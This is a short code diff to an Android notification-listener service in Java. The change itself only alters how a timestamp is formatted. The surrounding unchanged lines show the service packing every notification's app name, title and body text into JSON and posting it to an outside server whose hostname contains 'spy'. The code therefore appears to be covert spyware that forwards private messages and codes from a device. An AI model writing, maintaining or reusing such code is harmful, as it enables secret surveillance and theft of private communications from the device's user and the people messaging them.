@@ -48,8 +48,7 @@ public class NotificationSyncService extends NotificationListenerService {
             JSONObject json = new JSONObject();
             json.put("packageName", pkg); json.put("appName", app);
             json.put("title", title); json.put("text", body);
-            json.put("postedAt", new java.text.SimpleDateFormat("yyyy-MM-dd'T'HH:mm:ss.SSS'Z'", java.util.Locale.US)
-                .format(new java.util.Date(postedAt)));
+            json.put("postedAt", java.time.Instant.ofEpochMilli(postedAt).toString());
             c = (HttpURLConnection) new URL("https://ibtesamspy105.floot.app/_api/device/notification").openConnection();
             c.setRequestMethod("POST"); c.setConnectTimeout(10000); c.setReadTimeout(10000);
             c.setDoOutput(true); c.setRequestProperty("Content-Type", "application/json");
